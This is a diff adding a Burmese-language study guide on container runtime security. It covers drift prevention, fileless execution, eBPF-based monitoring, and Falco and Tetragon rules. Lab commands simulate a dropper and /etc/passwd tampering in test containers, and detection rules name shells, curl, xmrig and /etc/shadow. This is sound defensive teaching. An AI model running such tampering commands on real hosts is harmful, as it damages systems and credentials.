@@ -1,0 +1,454 @@
+### D.15.1 Runtime Protection ဆိုတာ ဘာလဲ၊ ဘာကြောင့် Image တစ်ခုချင်းစီအတွက် Policy လိုသလဲ (15.1) <SectionRef section="D.15" />
+
+Chapter 10 တွင် seccomp, AppArmor, SELinux ဖြင့် container လုပ်နိုင်သော အရာများကို ကန့်သတ်ခဲ့သည်။ ထိုကိရိယာများသည် runtime တွင် အလုပ်လုပ်သော်လည်း ပုံသေ (static) ကန့်သတ်ချက်များသာ ဖြစ်သည်။ Chapter 15 သည် ထိုအဆင့်ထက် တစ်ဆင့်တက်ပြီး **"container run နေစဉ် ဘာတွေ ဖြစ်နေသလဲ workload တစ်ခုချင်းစီအလိုက် တိတိကျကျ မြင်နိုင်ပြီး၊ ပုံမှန်မဟုတ်သည်ကို ချက်ချင်းဖမ်းနိုင်/တားနိုင်ရမည်"** ဟူသော မေးခွန်းကို ဖြေသည်။
+
+အရင်ဆုံး နေ့စဉ်ဘဝ ဥပမာတစ်ခု စဉ်းစားပါ။ ဆိုင်တစ်ဆိုင်တွင် တံခါးသော့နှင့် ဝင်ပေါက်စစ်ဆေးရေး (image scan, signature verify, admission control) ကောင်းနေသော်လည်း ဝန်ထမ်းအတုဝတ်ပြီး ဝင်လာသူ သို့မဟုတ် အထဲရောက်မှ ပစ္စည်းခိုးသူကို CCTV နှင့် လုံခြုံရေးအစောင့် မရှိလျှင် ဖမ်းမရပါ။ Runtime protection ဆိုသည်မှာ ထို CCTV နှင့် လုံခြုံရေးအစောင့် ဖြစ်သည်။ စာအုပ်က ဤစွမ်းရည်ကို **<TermTooltip term="Security Observability" meaningMy="Security နှင့်ဆိုင်သော event များ (process စတင်ခြင်း၊ ဖိုင်ဖွင့်ခြင်း၊ network ချိတ်ခြင်း) ကို container/Kubernetes identity ပါသော log နှင့် metric အဖြစ် ထုတ်ပေးပြီး ဘယ် workload က လုပ်သည်ကို ချက်ချင်းဆက်စပ်သိနိုင်စေသော စနစ်" sectionRef="D.15" />** ဟု ခေါ်သည်။ ရိုးရိုး Linux log များနှင့် မတူသည်မှာ event တိုင်းတွင် container name, image, Kubernetes pod, namespace, label စသည့် identity metadata များ ပါဝင်လာသဖြင့် incident response တွင် ဘယ် service က ပြဿနာဖြစ်နေသလဲ စက္ကန့်ပိုင်းအတွင်း ရှာနိုင်သည်။
+
+ဘာကြောင့် container များတွင် workload အလိုက် policy ရေးရလွယ်သနည်း။ Container architecture သည် monolith ကြီးတစ်ခုလုံးကို တစ်နေရာတည်းထည့်မည့်အစား microservice သေးသေးလေးများအဖြစ် ခွဲထုတ်ထားသည်။ Microservice တစ်ခုသည် အလုပ်တစ်ခုတည်းကိုသာ လုပ်သည်။ ဥပမာ ecommerce စနစ်ရှိ **"product search"** microservice သည် (၁) ingress သို့မဟုတ် load balancer မှ ဝယ်သူ၏ search request ကို လက်ခံ၊ (၂) product database သို့သာ ချိတ်ဆက်ရှာဖွေ၊ (၃) ရလဒ်ပြန်ပို့ပြီး log ရေးသည်သာ ဖြစ်သည်။ ထို့ကြောင့် ထို image မှ စတင်သော container အားလုံး လိုက်နာရမည့် **expected behavior profile (Container Image Runtime Policy)** ကို image တစ်ခုချင်းစီအတွက် (Kubernetes တွင် pod-by-pod အလိုက်) သတ်မှတ်နိုင်သည်။ Profile တွင် အဓိက အချက် ၄ ခု ပါသည်။
+
+1. **Network traffic:** Product search service သည် ingress/load balancer မှ inbound request နှင့် product database သို့ outbound connection (နှင့် health check/logging) မှလွဲ၍ အခြားဘယ်ကိုမှ မချိတ်သင့်ပါ။ Chapter 12 ၏ NetworkPolicy ဖြင့် L3/L4 ကန့်သတ်နိုင်သကဲ့သို့ L7 policy ဖြင့် `HTTP GET` request များကိုသာ ခွင့်ပြုနိုင်သည်။ Security tool အချို့သည် **recording mode** ဖြင့် normal traffic ကို အချိန်အတိုင်းအတာတစ်ခု စောင့်ကြည့်ကာ network policy အလိုအလျောက် တည်ဆောက်ပေးသည်။ Search service က cloud metadata IP (`169.254.169.254`) သို့မဟုတ် ပြင်ပ mining pool သို့ ချိတ်လျှင် ရှင်းရှင်းလင်းလင်း red flag ဖြစ်သည်။
+2. **Executables:** Product search ကို Go binary တစ်ခုတည်း (`productsearch`) ဖြင့် ရေးထားလျှင် container ထဲ၌ `productsearch` တစ်ခုတည်းသာ run သင့်သည်။ Python/Ruby ကဲ့သို့ scripted language ဖြစ်လျှင်ပင် shell ခေါ်ရန် မလိုပါက `sh`, `bash`, `zsh`, `curl`, `xmrig` ပေါ်လာလျှင် code injection သံသယဖြစ်ရမည်။ Production container သည် immutable ဖြစ်သင့်သဖြင့် admin က "maintenance" အတွက် `docker exec sh` ဝင်ခြင်းသည် attacker reverse shell ဖွင့်ခြင်းနှင့် security ရှုထောင့်မှ မခွဲခြားနိုင်သလောက် တူနေသည်။
+3. **File access:** Product search developer ရေးထားသော code က log နှင့် database secret ဖိုင်သာ ဖွင့်သည်ဟု ထင်ရသော်လည်း၊ တကယ်တမ်း OS runtime တွင် shared library နှင့် locale ဖိုင်များစွာ ဖွင့်ရသည်။ ဥပမာ ရိုးရှင်းသော `cat` command တစ်ခုတည်း run ရုံဖြင့် ဖိုင် ၂၀ ကျော် ဖွင့်ကြောင်း `opensnoop` ဖြင့် မြင်နိုင်သည်။
+4. **User/Group ID:** Container တစ်ခုသည် အလုပ်တစ်ခုတည်း လုပ်သဖြင့် non-root user identity တစ်ခုတည်းဖြင့်သာ run သင့်သည်။ Admission control နှင့် image scanning က စတင်မည့် UID ကို စစ်ပေးသော်လည်း defense in depth အတွက် runtime tool က process သည် `setuid(0)`/`setgid` ဖြင့် identity ပြောင်းရန် ကြိုးစားချိန်ကိုပါ ဖမ်းနိုင်ရမည်။
+
+ပထမဆုံး အဆင့်အနေဖြင့် container ၏ လက်ရှိ process များနှင့် user identity ကို ကိုယ်တိုင်စစ်ဆေးပါ။ Rocky Linux 9/10 တွင် rootless `podman` နှင့် `docker` နှစ်ခုလုံးတွင် တူညီစွာ အလုပ်လုပ်သည် (`docker` နေရာတွင် `podman` အစားထိုးနိုင်)။
+
+```bash
+docker run -d --name lt_search --user 10001:10001 \
+  docker.io/library/python:3.12-alpine python3 -m http.server 8000
+docker top lt_search -eo user,pid,comm
+docker exec lt_search id
+```
+
+- `--user 10001:10001`: container process ကို root မဟုတ်သော UID/GID တစ်ခုတည်းဖြင့် run သည် (policy ၏ user identity စည်းကမ်း)။ Port `8000` (unprivileged port ≥ 1024) သုံးထားသဖြင့် root မလိုဘဲ စတင်နိုင်သည်။
+- `docker top ... -eo user,pid,comm`: host ဘက်မှ container ထဲ run နေသော process များကို `ps` column format ဖြင့် စစ်သည်။
+- `docker exec ... id`: container အတွင်း လက်ရှိ active ဖြစ်နေသော UID/GID ကို အတည်ပြုသည်။
+
+မျှော်လင့်ရသော output (ပုံစံသာ — PID များ ကွဲမည်) -
+
+```text
+USER    PID     COMM
+10001   48210   python3
+uid=10001 gid=10001
+```
+
+အကယ်၍ `USER` တွင် `root` (`uid=0`) သို့မဟုတ် `python3` မဟုတ်သော `sh`/`curl` ပေါ်လာလျှင် expected profile ချိုးဖောက်မှု ဖြစ်သည်။
+
+File access ဘာကြောင့် လက်ဖြင့် allowlist ရေးရခက်သနည်းဆိုသည်ကို `opensnoop` (Rocky Linux 9 တွင် `bcc-tools` package) ဖြင့် စမ်းကြည့်ပါ။
+
+```bash
+# Terminal 1 (eBPF load ရန် root/CAP_BPF လိုသဖြင့် lab VM တွင်သာ run ပါ)
+sudo /usr/share/bcc/tools/opensnoop -n cat
+# Terminal 2
+cat /etc/hostname
+```
+
+- `-n cat`: `cat` process မှ ခေါ်သော `openat` syscall များကိုသာ စစ်ထုတ်ပြသည်။
+
+မျှော်လင့်ရသော output (ပုံစံသာ) -
+
+```text
+PID    COMM   FD ERR PATH
+45883  cat     3   0 /etc/ld.so.cache
+45883  cat     3   0 /lib64/libc.so.6
+45883  cat     3   0 /usr/lib/locale/locale-archive
+... (ancillary shared library & locale files 20+ ခု) ...
+45883  cat     3   0 /etc/hostname
+```
+
+ရိုးရှင်းသော `cat` တစ်ခုတည်းပင် `/etc/ld.so.cache`, `libc.so.6`, locale ဖိုင် ၂၀ ကျော်ကို ဖွင့်ရသဖြင့် အတွေ့အကြုံရှိ developer ပင် လက်ဖြင့် file allowlist အပြည့်ရေးလျှင် ကျန်ခဲ့တတ်သည်။ ထို့ကြောင့် လက်တွေ့တွင် နည်း ၂ မျိုး သုံးသည်- (၁) running container ကို auto-profile လုပ်ပြီး expected file set ထုတ်ခြင်း၊ (၂) မည်သည့် workload မျှ မဖတ်/မရေးသင့်သော **sensitive files** (ဥပမာ password hash ပါသော `/etc/shadow`၊ သို့မဟုတ် Kubernetes node တွင် unauthorized static pod ဖန်တီးနိုင်သော `/etc/kubernetes/manifests`) ကို အလုံးစုံ log/block လုပ်ခြင်း ဖြစ်သည်။
+
+စာအုပ်က **AI (LLM) ဖြင့် runtime policy ထုတ်ပေးခြင်း** ကိုလည်း ဆွေးနွေးသည်။ Code နှင့် observed behavior ကို AI က ခွဲခြမ်းစိတ်ဖြာပြီး autonomous segmentation နှင့် exploit protection policy များ အလိုအလျောက် ထုတ်ပေးနိုင်လာပြီဖြစ်သော်လည်း လက်ရှိတွင် ရလဒ်များ ရောနှောနေသေးသည်။ ထို့ကြောင့် AI သို့မဟုတ် auto-profiling မှ ထွက်လာသော policy ကို **audit (log-only) mode** ဖြင့်ဦးစွာ စမ်းပြီး လူသားက review လုပ်ပြီးမှ enforce အဆင့်သို့ တင်ပါ။
+
+### D.15.2 Executables, Drift Prevention နှင့် Fileless Execution (15.1) <SectionRef section="D.15" />
+
+အိမ်တစ်အိမ်ကို ဆောက်ပြီးသည့်အချိန် အခန်းတိုင်း ဓာတ်ပုံရိုက်ထားသည်ဟု စဉ်းစားပါ။ နောက်တစ်နေ့ အိမ်ထဲ မသိသော ပရိဘောဂအသစ် ပေါ်လာလျှင် တစ်စုံတစ်ယောက် ခိုးထည့်ထားမှန်း ချက်ချင်းသိနိုင်သည်။ Container image ကို build/scan လုပ်ချိန်သည် ထိုဓာတ်ပုံဖြစ်ပြီး၊ runtime တွင် image ထဲ မပါခဲ့သော binary အသစ်ပေါ်လာခြင်းကို **drift** ဟုခေါ်သည်။ **<TermTooltip term="Drift Prevention" meaningMy="Container စတင်ပြီးနောက် image ထဲ မပါခဲ့သော executable အသစ်ကို run ခွင့်မပြုခြင်း။ Scan လုပ်ချိန်က file fingerprint (hash) နှင့်တိုက်စစ်ပြီး ခွင့်ပြု/ပိတ်ဆို့သည်" sectionRef="D.15" />** ၏ စည်းမျဉ်းမှာ "executable file တစ်ခုကို run ချင်လျှင် image scan ချိန်ကတည်းက ရှိခဲ့ပြီး cryptographic fingerprint (hash) တူညီရမည်" ဟူ၍ ဖြစ်သည်။ ဖိုင်နာမည်ဖြင့်မဟုတ်ဘဲ hash ဖြင့် တိုက်စစ်သဖြင့် တိုက်ခိုက်သူက malware ကို `/usr/sbin/nginx` ဟု နာမည်တူအောင် အစားထိုးလျှင်ပင် ချက်ချင်း ဖမ်းမိ/တားနိုင်သည်။
+
+တိုက်ခိုက်သူများသည် disk-based drift check ကို ရှောင်ရန် **Fileless execution** ကိုလည်း သုံးကြသည်။ ဖိုင်ကို disk သို့ လုံးဝမရေးဘဲ RAM memory ထဲတွင်သာ executable ဖန်တီးပြီး run ခြင်း (ဥပမာ Linux တွင် `memfd_create()` ဖြင့် anonymous memory file ဖန်တီးကာ `execveat()` ခေါ်ခြင်း) ဖြစ်သည်။ Disk ပေါ် ဖိုင်မရှိသဖြင့် traditional file-scanning anti-malware များ မမြင်ပါ။ သို့သော် kernel-level eBPF runtime tool များသည် `execve`/`execveat` syscall ကို kernel ထဲမှ တိုက်ရိုက်စောင့်ကြည့်သဖြင့် memory မှ run သော fileless execution ကိုပါ မြင်နိုင်သည်။
+
+လက်တွေ့တွင် drift ကို အခြေခံအကျဆုံး ကာကွယ်နည်းမှာ **root filesystem ကို read-only ထားပြီး writable `/tmp` ကို `noexec` ကန့်သတ်ခြင်း** ဖြစ်သည်။
+
+```bash
+docker run -d --name lt_ro --read-only \
+  --tmpfs /tmp:rw,noexec,nosuid,size=16m \
+  --cap-drop ALL --security-opt no-new-privileges:true \
+  --user 10001:10001 \
+  docker.io/library/python:3.12-alpine python3 -m http.server 8000
+
+# Negative test 1: rootfs ပေါ် malware dropper ချကြည့်ခြင်း (ပျက်ရမည်)
+docker exec lt_ro sh -c 'echo hacked > /usr/local/bin/evil'
+
+# Negative test 2: /tmp တွင် ဖိုင်ရေးခွင့်ရှိသော်လည်း binary run ကြည့်ခြင်း (noexec ကြောင့် ပျက်ရမည်)
+docker exec lt_ro sh -c 'cp /bin/true /tmp/t && /tmp/t'
+
+# Positive test: /tmp တွင် scratch data ရေးခြင်း (အောင်မြင်ရမည်)
+docker exec lt_ro sh -c 'echo ok > /tmp/scratch && echo TMP_WRITE_OK'
+```
+
+- `--read-only`: container ၏ root filesystem ကို read-only mount လုပ်သဖြင့် binary အသစ်ထည့်ခြင်း၊ `/etc/passwd` ပြင်ခြင်းကို VFS အဆင့်တွင် `EROFS` ဖြင့် တားသည်။
+- `--tmpfs /tmp:rw,noexec,nosuid,size=16m`: app လိုအပ်သော ယာယီရေးခွင့်ကို RAM-backed `/tmp` တစ်နေရာတည်းတွင်သာ ပေးသည်။ `noexec` ကြောင့် `/tmp` ထဲ download ချထားသော binary ကို run မရ၊ `nosuid` ကြောင့် setuid bit အသက်မဝင်၊ `size=16m` ကြောင့် RAM ပြည့်အောင် DoS မလုပ်နိုင်ပါ။
+- `--cap-drop ALL` + `--security-opt no-new-privileges:true`: kernel capability အားလုံး ဖြုတ်ပြီး setuid/file capability ဖြင့် privilege မတက်နိုင်အောင် ပိတ်သည်။
+
+မျှော်လင့်ရသော output -
+
+```text
+sh: can't create /usr/local/bin/evil: Read-only file system
+sh: /tmp/t: Permission denied
+TMP_WRITE_OK
+```
+
+Read-only မဖွင့်ထားသော container တွင် drift ဖြစ်မဖြစ် စစ်ရန် `docker diff` (သို့မဟုတ် `podman diff`) ကို သုံးသည်။
+
+```bash
+docker run -d --name lt_rw docker.io/library/alpine:3.20 sleep 600
+docker exec lt_rw sh -c 'echo x > /usr/bin/dropper; echo y >> /etc/passwd'
+docker diff lt_rw
+```
+
+- `docker diff`: container ၏ writable overlay layer တွင် image နှင့် ကွာခြားသွားသော ဖိုင်တိုင်းကို ပြသည်။ `A` = Added၊ `C` = Changed၊ `D` = Deleted ဖြစ်သည်။
+
+မျှော်လင့်ရသော output -
+
+```text
+C /etc
+C /etc/passwd
+C /usr
+C /usr/bin
+A /usr/bin/dropper
+```
+
+**Production တွင် immutable container တစ်ခု၏ `docker diff` / `podman diff` သည် output တစ်ကြောင်းမျှ မပြသင့်ပါ။** `/usr/bin/dropper` သို့မဟုတ် `/etc/passwd` ကဲ့သို့ ပြောင်းလဲမှု ပေါ်လာလျှင် compromise သို့မဟုတ် drift signal ဖြစ်သည်။ Kubernetes တွင် ဤကာကွယ်မှုနှင့် ညီမျှသည်မှာ `securityContext.readOnlyRootFilesystem: true` + `emptyDir` (`medium: Memory`) ဖြစ်သည်။
+
+### D.15.3 Technology Options: LD_PRELOAD, ptrace, LSM မှ Kernel eBPF CO-RE သို့ ဆင့်ကဲပြောင်းလဲမှု (15.2) <SectionRef section="D.15" />
+
+Runtime policy ကို enforce သို့မဟုတ် monitor လုပ်ရန် နှစ်များတစ်လျှောက် နည်းပညာ ၄ မျိုး သုံးခဲ့ကြသည်။ ယနေ့ခေတ်တွင် ဘာကြောင့် **eBPF** က စံနှုန်းဖြစ်လာသနည်း နားလည်ရန် ရှေးနည်းလမ်း ၃ ခု၏ အားနည်းချက်များကို သိထားရမည်။
+
+1. **`LD_PRELOAD` (Dynamic Library Interception):** ရုံးအဝင်ဝရှိ ဧည့်ကြိုစားပွဲတွင် ဖုန်းခေါ်ဆိုမှုတိုင်းကို ကြားဖြတ်နားထောင်ခြင်းနှင့် တူသည်။ Linux တွင် dynamic executable စတင်တိုင်း `/etc/ld.so.cache` မှတစ်ဆင့် shared library (`libc`) ကို ခေါ်ယူရာ `LD_PRELOAD` ဖြင့် custom wrapper ကို ကြားထဲထည့်၍ syscall wrapper များကို စောင့်ကြည့်နိုင်သည်။ သို့သော် **ကြီးမားသော အားနည်းချက် ၃ ခု** ရှိသည်-
+   - **Static binary များကို လုံးဝမမြင်:** Go နှင့် Rust application များ (သို့မဟုတ် attacker က static compile လုပ်ထားသော malware) သည် `libc` ကို dynamic မချိတ်ဘဲ syscall တိုက်ရိုက်ခေါ်သဖြင့် `LD_PRELOAD` ကို လွယ်လွယ်ကျော်သွားသည်။
+   - **Bypass လုပ်ရလွယ်:** Malicious process က `LD_PRELOAD` environment variable ကို ဖျက်/ပြောင်းလဲရုံဖြင့် ရှောင်ထွက်နိုင်သည်။
+   - **C library ကွဲပြားမှု:** Container image တစ်ခုက `glibc` (Rocky/Debian)၊ နောက်တစ်ခုက `musl` (Alpine) သုံးသဖြင့် version အားလုံးနှင့် ကိုက်သော wrapper ထိန်းသိမ်းရန် ခက်သည်။
+2. **`ptrace` (Debugger Syscall):** `strace` နှင့် `gdb` တို့ သုံးသော Linux syscall ဖြစ်ပြီး process တစ်ခုက အခြား process ၏ syscall တိုင်းကို ရပ်တန့်စစ်ဆေးနိုင်သည်။ သို့သော် security tool အဖြစ် မသင့်တော်ပါ-
+   - **Context-switch overhead အလွန်များ:** Syscall breakpoint တိုင်းတွင် traced process မှ tracing process သို့ context switch လုပ်ရ၍ production performance ပြင်းပြင်းထန်ထန် ကျသည်။
+   - **Anti-debugging evasion:** Traced ဖြစ်နေကြောင်း malware က အလွယ်သိနိုင်ပြီး အပြုအမူပြောင်းကာ ဖုံးကွယ်နိုင်သည်။
+   - **High risk & Yama restriction:** `ptrace` သည် memory ဖတ်/code inject လုပ်နိုင်၍ `CAP_SYS_PTRACE` capability ဖြင့် ကန့်သတ်ထားသည် (default container နှင့် rootless container တွင် မပေးပါ)။ Linux distro အများစုကလည်း Yama LSM ဖြင့် direct child process ကိုသာ attach ခွင့်ပေးသည်။
+3. **Seccomp, AppArmor နှင့် SELinux (Static Kernel Controls):** Chapter 10 တွင် လေ့လာခဲ့သော ဤနည်းပညာများသည် defense in depth အတွက် မရှိမဖြစ်ဖြစ်သော်လည်း runtime security tool အဖြစ် ၃ ချက် လိုအပ်ချက်ရှိသည်- (၁) syscall number/path/label အခြေခံ static rule သာ ဖြစ်၍ container တစ်ခုချင်းစီအလိုက် dynamic behavior ရေးရခက်သည်၊ (၂) container/Kubernetes identity ပါသော security observability context မပေးနိုင်၊ (၃) static profile အတွင်းမှာပင် privilege escalation, fileless execution, lateral movement ဖြစ်နိုင်သည်။
+4. **Kernel-Based Runtime Security & eBPF CO-RE:** Container အားလုံးသည် **host kernel တစ်ခုတည်းကို မျှဝေသုံးသည်**။ File ဖွင့်ခြင်း၊ network ချိတ်ခြင်း၊ process စတင်ခြင်း၊ capability စစ်ခြင်း အားလုံး kernel ကို ဖြတ်ရသဖြင့် kernel သည် အဆောက်အအုံတစ်ခုလုံး၏ အဓိကဝင်ပေါက်တွင် တပ်ထားသော CCTV နှင့် တူသည်။ Sidecar ထည့်စရာမလိုဘဲ security tool lifecycle သည် app container များနှင့် လွတ်လပ်သည်။
+
+အတိတ်တွင် kernel ထဲ code ထည့်ရန် **kernel module** တစ်ခုတည်းသာ ရှိခဲ့သည်။ Kernel module crash ဖြစ်လျှင် host တစ်ခုလုံး kernel panic ဖြင့် ကျသွားသည်။ ဥပမာ RHEL 9 / Rocky Linux 9 သည် နှစ်ပေါင်းများစွာ စမ်းသပ်ခိုင်မာထားသော 5.14 kernel ကို သုံးသော်လည်း၊ အသုံးပြုသူနည်းသော third-party kernel module တွင် bug များစွာရှိနိုင်၍ enterprise များစွာက kernel module load ခွင့်ကို ပိတ်ထားသည်။ ယခုခေတ်တွင် **<TermTooltip term="eBPF CO-RE" meaningMy="eBPF program များကို kernel ထဲ dynamic load ပြီး verifier က crash/infinite loop မဖြစ်စေကြောင်း load မတိုင်မီ စစ်ပေးသည်။ CO-RE (Compile Once, Run Everywhere) သည် kernel version အမျိုးမျိုးတွင် BTF type info ဖြင့် ပြန်မ compile ဘဲ run နိုင်စေသည်" sectionRef="D.15" />** က kernel module ကို အစားထိုးလိုက်ပြီ။ Falco ၏ `modern_ebpf` driver နှင့် Cilium Tetragon တို့သည် CO-RE ကို အခြေခံပြီး ဟောင်းသော Falco kernel module / legacy eBPF probe များသည် deprecated ဖြစ်သွားပြီ ဖြစ်သည်။
+
+| နည်းပညာ | နေရာ | Static Go/Rust မြင်လား | Overhead | K8s Observability / Enforcement |
+|---|---|---|---|---|
+| `LD_PRELOAD` | User space (`libc`) | မမြင် (blind) | နည်း | Bypass လွယ်၊ modern container အတွက် မသင့် |
+| `ptrace` | Syscall / tracer | မြင် | အလွန်များ | Anti-debug လွယ်၊ `CAP_SYS_PTRACE` အန္တရာယ် |
+| Seccomp / SELinux | Kernel (static) | မြင် | နည်း | Static isolation ကောင်း၊ K8s context/observability မပါ |
+| Kernel Module | Kernel (unverified) | မြင် | နည်း | Crash လျှင် host တစ်ခုလုံးကျ၊ enterprise များ ပိတ် |
+| **eBPF CO-RE** | **Kernel (verified)** | **မြင် (syscall/LSM)** | **အလွန်နည်း** | **Sidecarless, K8s enriched, in-kernel `Sigkill` ရ** |
+
+သင့် Rocky Linux 9/10 host တွင် Yama `ptrace` ကန့်သတ်ချက်နှင့် eBPF CO-RE အတွက် BTF support ရှိမရှိ စစ်ဆေးပါ။
+
+```bash
+cat /proc/sys/kernel/yama/ptrace_scope
+ls -la /sys/kernel/btf/vmlinux
+```
+
+- `ptrace_scope = 1`: direct child process ကိုသာ `ptrace` ခွင့်ပြုသော Yama restricted mode (0 = unrestricted, 2 = admin-only, 3 = no attach)။
+- `/sys/kernel/btf/vmlinux`: ဤဖိုင် ရှိနေခြင်းသည် kernel တွင် BTF (BPF Type Format) ပါဝင်ပြီး eBPF CO-RE (`modern_ebpf`, Tetragon) ကို kernel header install စရာမလိုဘဲ တိုက်ရိုက် run နိုင်ကြောင်း သက်သေဖြစ်သည်။
+
+မျှော်လင့်ရသော output -
+
+```text
+1
+-r--r--r-- 1 root root 5842112 ... /sys/kernel/btf/vmlinux
+```
+
+ယခု host kernel ပေါ်ရှိ eBPF sensor က container အတွင်း ဖြစ်ပျက်နေသည်ကို ဘယ်လိုမြင်သနည်း `execsnoop` (Rocky Linux 9 တွင် `sudo dnf install -y bcc-tools`) ဖြင့် လက်တွေ့ကြည့်ပါ။
+
+```bash
+# Terminal 1 (eBPF load ခွင့် root လို၍ lab VM တွင်သာ run ပါ)
+sudo /usr/share/bcc/tools/execsnoop -T
+# Terminal 2
+docker run --rm -d --name lt_nginx docker.io/library/nginx:1.27-alpine
+docker exec lt_nginx ls /etc
+```
+
+- `-T`: event တိုင်းအတွက် timestamp ကော်လံ ထည့်ပေးသည်။
+
+မျှော်လင့်ရသော output (ပုံစံသာ — PID များ ကွဲမည်) -
+
+```text
+TIME     PCOMM            PID    PPID   RET ARGS
+12:01:02 docker           43495  38722    0 /usr/bin/docker run --rm -d --name lt_nginx ...
+12:01:02 containerd-shim  43505    744    0 /usr/bin/containerd-shim-runc-v2 ... start
+12:01:02 runc             43524  43513    0 /usr/bin/runc ... create --bundle /run/containerd/...
+12:01:02 iptables         43543   3127    0 /usr/sbin/iptables --wait -t raw -A PREROUTING ...
+12:01:02 runc             43555  43513    0 /usr/bin/runc ... start ...
+12:01:02 docker-entrypoi  43537  43513    0 /docker-entrypoint.sh nginx -g daemon off;
+12:01:02 find             43561  43537    0 /usr/bin/find /docker-entrypoint.d/ ...
+12:01:02 nginx            43537  43513    0 /usr/sbin/nginx -g daemon off;
+12:01:15 ls               43889  43877    0 /bin/ls /etc
+```
+
+ဤ `execsnoop` trace မှ စာအုပ်က ထောက်ပြသော **အရေးကြီးဆုံး သင်ခန်းစာ ၂ ခု** ရှိသည်-
+
+1. **Host eBPF သည် namespace/cgroup ကို ဖောက်မြင်သည်:** Container ကို PID/mount namespace ဖြင့် ခွဲထုတ်ထားသော်လည်း shared host kernel ကို သုံးသဖြင့် `execsnoop` က container creation chain (`docker` → `containerd-shim` → `runc` → `iptables`) နှင့် container အတွင်း `docker exec` မှ `ls` အထိ အကုန်မြင်သည်။ သို့သော် `execsnoop` သည် raw host view သာဖြစ်၍ "ဘယ် container/pod လဲ" မပါသဖြင့် Falco/Tetragon က cgroup/namespace metadata ဖြင့် enrich လုပ်ပေးရသည်။
+2. **Initialization Phase နှင့် Steady-State Phase ကွာခြားချက်:** `nginx` စတင်ချိန်တွင် `/docker-entrypoint.sh` က config script များရှာရန် `find` နှင့် အခြား process ၁၆ ခုခန့်ကို ပုံမှန်အတိုင်း run သည်။ ထို့နောက် steady-state ရောက်သွားလျှင် `nginx` တစ်ခုတည်းသာ ရှိသင့်သည်။ စတင်ချိန်တွင် `find` run ခြင်းသည် ပုံမှန်ဖြစ်သော်လည်း နာရီပိုင်းအကြာတွင် `find` ထပ်ပေါ်လာလျှင် attacker က filesystem reconnaissance လုပ်နေသည့် လက္ခဏာဖြစ်နိုင်သည်။ Runtime policy ရေးရာတွင် startup phase နှင့် steady-state phase ကို ခွဲခြားစဉ်းစားရသည်။
+
+### D.15.4 Container Runtime Security Tools: Falco, Cilium Tetragon, Tracee နှင့် Inspektor Gadget (15.3) <SectionRef section="D.15" />
+
+ယနေ့ခေတ် container-aware open-source runtime security tool များအားလုံး eBPF ပေါ်တွင် တည်ဆောက်ထားသည်။ စာအုပ်တွင် အဓိက tool ၄ ခုကို နှိုင်းယှဉ်ဖော်ပြထားသည်။
+
+| ကိရိယာ | အဓိကအလုပ် | Filtering / Evaluation နေရာ | Enforcement | အသုံးတည့်ဆုံးနေရာ |
+|---|---|---|---|---|
+| **Falco** (CNCF Graduated) | Detection + Alert | Kernel မှ စု၊ **User space** တွင် rule စစ် | ပုံမှန်အားဖြင့် Alert သာ (user-space response engine လို) | NIST/PCI-DSS community rules များစွာဖြင့် SIEM alert ထုတ်ခြင်း |
+| **Cilium Tetragon** (CNCF) | Observability + Enforcement | **In-kernel filtering** (selector ဖြင့်) | **In-kernel synchronous** (`Sigkill`, `Override`) + LSM API | Low-overhead production enforcement, process ancestry forensics, virtual patching |
+| **Tracee** (Aqua Security) | Detection + Forensic Logging | Kernel မှ စု + တစ်စိတ်တစ်ပိုင်း in-kernel filter | Detection/logging အဓိက (Tetragon လောက် filtering မနက်) | Event audit trail logging နှင့် detection |
+| **Inspektor Gadget** (CNCF) | Live K8s Observability & Debugging | eBPF "gadgets" (on-demand attach) | Detection/enforcement engine မဟုတ် | Live incident investigation နှင့် baseline profile တည်ဆောက်ခြင်း |
+
+**Falco** သည် community rule စုစည်းမှု အကြီးမားဆုံးဖြစ်ပြီး NIST, PCI-DSS compliance rule များ ပါဝင်သည်။ Event များကို kernel (`modern_ebpf` driver) မှ ကောက်ယူပြီး user space သို့ ပို့ကာ YAML rule နှင့် တိုက်စစ်၍ Kubernetes pod/namespace/label enrichment ဖြင့် alert ထုတ်သည်။
+
+```yaml
+# /etc/falco/rules.d/custom_shell.yaml
+- rule: Shell Spawned in Container
+  desc: Detect an interactive shell started inside a container
+  condition: >
+    evt.type in (execve, execveat) and evt.dir = < and container.id != host
+    and proc.name in (bash, sh, zsh, ash) and proc.tty != 0
+  output: >
+    Shell in container (user=%user.name container=%container.name
+    image=%container.image.repository cmd=%proc.cmdline)
+  priority: WARNING
+  tags: [container, shell, mitre_execution]
+```
+
+- `evt.type in (execve, execveat) and evt.dir = <`: process အသစ် စတင်ပြီး (`<` = syscall exit) event ကို ဖမ်းသည်။
+- `container.id != host`: host shell များကို မဖမ်းဘဲ container အတွင်းသာ စစ်သည်။
+- `proc.tty != 0`: interactive terminal ပါသော shell ကို စစ်ထုတ်သည်။
+- `output`: `%container.name`, `%container.image.repository` တို့သည် security observability enrichment field များဖြစ်သည်။
+
+**Cilium Tetragon** သည် Kubernetes identity အပြင် **timing details နှင့် process ancestry** (parent → child → grandchild exec chain) ကိုပါ မှတ်တမ်းတင်ပေးသဖြင့် "ဒီ shell ကို ဘယ် web worker process ကနေ စဖွင့်တာလဲ" ဟု forensics လုပ်ရာတွင် အလွန်အသုံးဝင်သည်။ Falco နှင့် အဓိကကွာခြားချက် ၃ ခုမှာ (၁) **in-kernel filtering** ကြောင့် policy နှင့် ကိုက်သော event များသာ user space သို့ တက်သဖြင့် performance overhead အလွန်နည်းခြင်း၊ (၂) AppArmor/SELinux သုံးသော **Linux Security Module (LSM) API** ကို eBPF ဖြင့် dynamic ချိတ်နိုင်ခြင်း၊ (၃) **synchronous in-kernel enforcement** ဖြင့် `Sigkill` သို့မဟုတ် `Override` (return code ပြောင်းခြင်း) ကို user space သို့ မရောက်မီ kernel ထဲမှ ချက်ချင်းလုပ်နိုင်ခြင်း ဖြစ်သည်။ ထို့အပြင် Prometheus metric များ ထုတ်ပေး၍ Grafana/Splunk တွင် မြင်နိုင်သည်။
+
+```yaml
+apiVersion: cilium.io/v1alpha1
+kind: TracingPolicy
+metadata:
+  name: block-shadow-write
+spec:
+  kprobes:
+  - call: "security_file_permission"
+    syscall: false
+    args:
+    - {index: 0, type: "file"}
+    - {index: 1, type: "int"} # 0x04 = MAY_READ, 0x02 = MAY_WRITE
+    selectors:
+    - matchArgs:
+      - {index: 0, operator: "Equal", values: ["/etc/shadow"]}
+      - {index: 1, operator: "Equal", values: ["2"]}
+      matchActions:
+      - action: Sigkill
+```
+
